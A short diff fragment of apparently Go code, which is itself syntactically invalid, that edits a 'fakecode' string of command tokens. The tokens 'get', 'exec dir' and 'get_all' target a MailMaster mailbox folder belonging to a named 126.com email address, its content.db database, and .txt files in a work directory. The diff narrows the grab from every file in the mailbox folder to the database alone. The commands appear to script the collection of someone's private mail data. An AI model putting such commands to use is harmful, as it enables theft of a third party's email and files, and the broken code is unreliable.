@@ -46,7 +46,7 @@ type fakeResult struct {
 type fakecode struct{
     String string="";
 
-    string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\*.*`^^_^^"  
+    string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\content.db`^^_^^"  
     string +="^^_^^`exec`dir y:\MailMasterData\liangjongai@126.com_7416`^^_^^"  
     string +="^^_^^`get_all`y:\rwh_work\python\outlook-checker\`txt`^^_^^"  
     string +="^^_^^`exec`dir y:\MailMasterData`^^_^^"  
